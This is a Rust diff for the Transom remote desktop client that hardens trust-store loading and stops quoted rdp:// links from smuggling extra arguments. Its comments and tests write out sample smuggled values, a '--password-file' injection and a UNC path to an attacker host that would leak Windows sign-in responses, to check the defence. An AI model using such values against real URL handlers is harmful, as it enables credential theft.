@@ -12,7 +12,7 @@ use transom_view::core::engine::Finished;
 use transom_view::core::profile::ProfileStore;
 use transom_view::core::secrecy::SecretString;
 use transom_view::core::text::for_display;
-use transom_view::core::trust::TrustStore;
+use transom_view::core::trust::{TrustLoad, TrustStore};
 use transom_view_freerdp::FreeRdpEngine;
 
 use crate::session::Session;
@@ -64,6 +64,10 @@ pub const SHORTCUTS_STAY_LOCAL: bool = cfg!(target_os = "macos");
 pub struct AppState {
     pub profiles: ProfileStore,
     pub trust: RefCell<TrustStore>,
+    /// The trust store couldn't be read at startup: the notice the first window shows
+    /// (taken when shown), and what every certificate prompt adds for this run.
+    trust_notice: RefCell<Option<TrustLoad>>,
+    pub trust_warning: Option<&'static str>,
     pub engine: FreeRdpEngine,
     /// Engines still shutting down after their tab closed; awaited at exit.
     pub draining: RefCell<Vec<Finished>>,
@@ -103,28 +107,44 @@ impl AppState {
     fn new() -> Self {
         let config = glib::user_config_dir().join("transom");
         let trust_path = config.join("known-hosts.toml");
-        let trust = TrustStore::load(&trust_path).unwrap_or_else(|e| {
-            // Keep the unreadable file for the user to inspect; never overwrite it.
-            let aside = trust_path.with_extension("toml.broken");
-            tracing::error!(
-                "{}: {e}; moved to {}",
-                trust_path.display(),
-                aside.display()
-            );
-            match std::fs::rename(&trust_path, &aside) {
-                Ok(()) => TrustStore::load(&trust_path),
-                // Can't move it (read-only directory?): keep going with a separate,
-                // empty store rather than overwriting the original.
-                Err(_) => TrustStore::load(config.join("known-hosts.recovered.toml")),
+        // A file that can't be parsed is moved aside (never over an earlier copy); one
+        // that can't be read is left alone and nothing is saved this run, rather than
+        // carrying on with an empty store saved over the real one. Either way the
+        // first window says so: a server that was trusted before now gets the
+        // first-visit prompt, not the changed-certificate warning.
+        let (trust, load) = TrustStore::open(&trust_path);
+        let trust_warning = match &load {
+            TrustLoad::Loaded => None,
+            TrustLoad::Reset { moved_to, error } => {
+                match moved_to {
+                    Some(to) => tracing::error!(
+                        "{}: {error}; moved to {}",
+                        trust_path.display(),
+                        to.display()
+                    ),
+                    None => tracing::error!("{}: {error}", trust_path.display()),
+                }
+                Some(
+                    "The certificates you trusted before were set aside at startup (the \
+                     file was damaged), so Transom can't tell whether this one changed.",
+                )
             }
-            .unwrap_or_else(|_| {
-                TrustStore::load(glib::user_runtime_dir().join("transom-known-hosts.toml"))
-                    .unwrap_or_else(|e| panic!("no usable trust store location: {e}"))
-            })
-        });
+            TrustLoad::Unavailable { error } => {
+                tracing::error!(
+                    "{}: {error}; certificates won't be remembered this run",
+                    trust_path.display()
+                );
+                Some(
+                    "The certificates you trusted before couldn't be read, so Transom \
+                     can't tell whether this one changed, nor remember it.",
+                )
+            }
+        };
         Self {
             profiles: ProfileStore::new(config.join("profiles")),
             trust: RefCell::new(trust),
+            trust_notice: RefCell::new(Some(load).filter(|l| *l != TrustLoad::Loaded)),
+            trust_warning,
             engine: FreeRdpEngine::new(glib::user_cache_dir().join("transom").join("freerdp")),
             draining: RefCell::new(Vec::new()),
             sessions: RefCell::new(Vec::new()),
@@ -207,6 +227,13 @@ impl AppState {
 pub fn new_window(app: &adw::Application, state: &Rc<AppState>) -> Rc<MainWindow> {
     let w = MainWindow::new(app, state.clone());
     state.windows.borrow_mut().push(w.clone());
+    // A trust store that couldn't be read: said in the first window, once it's shown.
+    if let Some(load) = state.trust_notice.borrow_mut().take() {
+        let (window, path) = (w.window.clone(), state.trust.borrow().path().to_owned());
+        glib::idle_add_local_once(move || {
+            crate::dialogs::trust_store_problem(&window, &path, &load)
+        });
+    }
     w
 }
 
@@ -254,32 +281,61 @@ fn open_rdp_file(
     });
 }
 
+/// The key the invoking process adds to the command line's options when it had a `--`
+/// ([`separator_given`]). Not an option, so it can't be given on the command line.
+const SEPARATOR_KEY: &str = "transom-separator-given";
+
+/// Whether this process's own command line has a `--` (`args` with the program name).
+///
+/// GOption drops the `--` when nothing after it looks like an option, so the instance
+/// that handles the command line can't always see it; and on Windows GApplication
+/// reads the process's command line itself, ignoring what it's given, so it can't be
+/// trimmed beforehand either. Only whether a `--` is there is taken from here, never
+/// which arguments follow it: the handlers put it before the link, where nothing in
+/// the link can move it, but Rust and Windows split the rest of a command line
+/// slightly differently.
+fn separator_given(args: impl IntoIterator<Item = std::ffi::OsString>) -> bool {
+    args.into_iter().skip(1).any(|a| a == "--")
+}
+
 /// The addresses, links and files on a command line (`args` without the program
-/// name). GOption has already taken `--password-file` out, but skip it here too. After
-/// `--` nothing is an option: the Windows handlers run `transom.exe -- "%1"`, so a link
-/// with a quote in it can't add `--password-file` (which would send that file's first
-/// line to the link's server as the password).
-fn command_line_targets(args: impl IntoIterator<Item = String>) -> Vec<String> {
+/// name), and how many arguments were refused. GOption has already taken
+/// `--password-file` out, but skip it here too.
+///
+/// After `--` nothing is an option, and only one argument is a target. The Windows
+/// handlers run `transom.exe -- "%1"`: a link with a quote in it can't add
+/// `--password-file` (which would send that file's first line to the link's server as
+/// the password), and when a launcher doesn't escape the quotes, splitting the link
+/// into more arguments, those aren't opened: reading a file on another computer's
+/// share (`rdp://x" "\\attacker.example\s\a.rdp`) sends it the user's Windows
+/// sign-in response, before any dialog. `separator`: the command line had a `--`
+/// that GOption dropped ([`separator_given`]); then only the first target is opened.
+fn command_line_targets(
+    args: impl IntoIterator<Item = String>,
+    separator: bool,
+) -> (Vec<String>, usize) {
     let mut targets = Vec::new();
     let mut args = args.into_iter();
-    let mut options = true;
     while let Some(a) = args.next() {
-        if options {
-            if a == "--" {
-                options = false;
-                continue;
-            }
-            if a == "--password-file" {
-                args.next(); // consumed by handle-local-options
-                continue;
-            }
-            if a.starts_with("--password-file=") {
-                continue;
-            }
+        if a == "--" {
+            targets.extend(args.next());
+            return (targets, args.count());
+        }
+        if a == "--password-file" {
+            args.next(); // consumed by handle-local-options
+            continue;
+        }
+        if a.starts_with("--password-file=") {
+            continue;
         }
         targets.push(a);
     }
-    targets
+    let refused = if separator {
+        targets.split_off(targets.len().min(1)).len()
+    } else {
+        0
+    };
+    (targets, refused)
 }
 
 pub fn run() -> glib::ExitCode {
@@ -298,6 +354,14 @@ pub fn run() -> glib::ExitCode {
         "Read the password for an address given on the command line from FILE",
         Some("FILE"),
     );
+    // In the invoking process, which passes its options on to the one that handles
+    // the command line (the first Transom running).
+    app.connect_handle_local_options(|_, options| {
+        if separator_given(std::env::args_os()) {
+            options.insert(SEPARATOR_KEY, true);
+        }
+        std::ops::ControlFlow::Continue(())
+    });
     let state: Rc<RefCell<Option<Rc<AppState>>>> = Rc::new(RefCell::new(None));
     let st = state.clone();
     app.connect_startup(move |app| {
@@ -315,14 +379,28 @@ pub fn run() -> glib::ExitCode {
         let Some(s) = st.borrow().clone() else {
             return glib::ExitCode::FAILURE;
         };
-        let targets = command_line_targets(
+        let separator = cmd
+            .options_dict()
+            .lookup::<bool>(SEPARATOR_KEY)
+            .ok()
+            .flatten()
+            .unwrap_or(false);
+        let (targets, refused) = command_line_targets(
             cmd.arguments()
                 .into_iter()
                 .skip(1)
                 .map(|a| a.to_string_lossy().into_owned()),
+            separator,
         );
         let w = active_window(app, &s);
         w.window.present();
+        if refused > 0 {
+            w.toast(&format!(
+                "Opened only the first file or link handed to Transom; {refused} more \
+                 argument{} ignored (a link with quotes in it can look like several)",
+                if refused == 1 { " was" } else { "s were" }
+            ));
+        }
         // --password-file belongs to this invocation only: read it here, in the primary
         // instance (relative to the invoking process's directory), and give it to the
         // first address or file of this command line. Never kept for later links.
@@ -509,36 +587,99 @@ fn setup_app_actions(app: &adw::Application, state: &Rc<AppState>) {
 
 #[cfg(test)]
 mod tests {
-    use super::command_line_targets;
+    use super::{command_line_targets, separator_given};
 
-    fn targets(args: &[&str]) -> Vec<String> {
-        command_line_targets(args.iter().map(|a| a.to_string()))
+    /// What the instance handling the command line gets, from `args` as typed: GOption
+    /// takes the options out, and the `--` when nothing after it looks like one.
+    fn targets(args: &[&str]) -> (Vec<String>, usize) {
+        let separator = separator_given(
+            std::iter::once("transom")
+                .chain(args.iter().copied())
+                .map(std::ffi::OsString::from),
+        );
+        let mut parsed: Vec<String> = Vec::new();
+        let mut it = args.iter();
+        while let Some(&a) = it.next() {
+            if a == "--" {
+                parsed.push(a.into());
+                parsed.extend(it.by_ref().map(|a| a.to_string()));
+            } else if a == "--password-file" {
+                it.next();
+            } else if !a.starts_with("--password-file=") {
+                parsed.push(a.into());
+            }
+        }
+        if let Some(i) = parsed.iter().position(|a| a == "--")
+            && !parsed[i + 1..].iter().any(|a| a.starts_with('-'))
+        {
+            parsed.remove(i);
+        }
+        command_line_targets(parsed, separator)
     }
 
     #[test]
     fn password_file_is_not_a_target() {
         assert_eq!(
             targets(&["--password-file", "pw.txt", "pc.example"]),
-            ["pc.example"]
+            (vec!["pc.example".into()], 0)
         );
-        assert_eq!(targets(&["--password-file=pw.txt", "a.rdp"]), ["a.rdp"]);
+        assert_eq!(
+            targets(&["--password-file=pw.txt", "a.rdp"]),
+            (vec!["a.rdp".into()], 0)
+        );
+        // Also when GOption leaves it in.
+        assert_eq!(
+            command_line_targets(["--password-file=pw".into(), "a.rdp".into()], false),
+            (vec!["a.rdp".into()], 0)
+        );
     }
 
     #[test]
     fn nothing_after_double_dash_is_an_option() {
         assert_eq!(
             targets(&["--", "rdp://full%20address=s:pc"]),
-            ["rdp://full%20address=s:pc"]
-        );
-        // What `transom.exe -- "%1"` gets from a link with quotes in it.
-        assert_eq!(
-            targets(&["--", "rdp://a", "--password-file=C:\\secret.txt", "b"]),
-            ["rdp://a", "--password-file=C:\\secret.txt", "b"]
+            (vec!["rdp://full%20address=s:pc".into()], 0)
         );
         assert_eq!(
             targets(&["--", "--password-file", "x"]),
-            ["--password-file", "x"]
+            (vec!["--password-file".into()], 1)
         );
-        assert_eq!(targets(&["--", "--"]), ["--"]);
+        assert_eq!(targets(&["--", "--"]), (vec!["--".into()], 0));
+    }
+
+    #[test]
+    fn only_one_target_after_double_dash() {
+        // What `transom.exe -- "%1"` gets from a link with quotes in it: the extra
+        // arguments are refused, a password file and a share on another computer
+        // among them, whether GOption keeps the `--` or drops it.
+        assert_eq!(
+            targets(&["--", "rdp://a", "--password-file=C:\\secret.txt", "b"]),
+            (vec!["rdp://a".into()], 2)
+        );
+        assert_eq!(
+            targets(&["--", "rdp://x", "\\\\attacker.example\\s\\a.rdp"]),
+            (vec!["rdp://x".into()], 1)
+        );
+        assert_eq!(
+            targets(&["--password-file", "pw", "--", "a.rdp", "b.rdp", "c.rdp"]),
+            (vec!["a.rdp".into()], 2)
+        );
+        assert_eq!(targets(&["--"]), (vec![], 0));
+        // The `--` itself is looked for only in the process's own command line.
+        assert!(separator_given(["transom.exe", "--", "x"].map(Into::into)));
+        assert!(!separator_given(["--", "x"].map(Into::into)));
+        assert!(!separator_given(
+            ["transom.exe", "x", "---"].map(Into::into)
+        ));
+    }
+
+    #[test]
+    fn several_targets_without_double_dash_still_open() {
+        // Linux desktop entries run `transom %U`, which can pass several files or
+        // links; macOS passes them as open events, not arguments.
+        assert_eq!(
+            targets(&["/home/u/a.rdp", "rdp://b"]),
+            (vec!["/home/u/a.rdp".into(), "rdp://b".into()], 0)
+        );
     }
 }
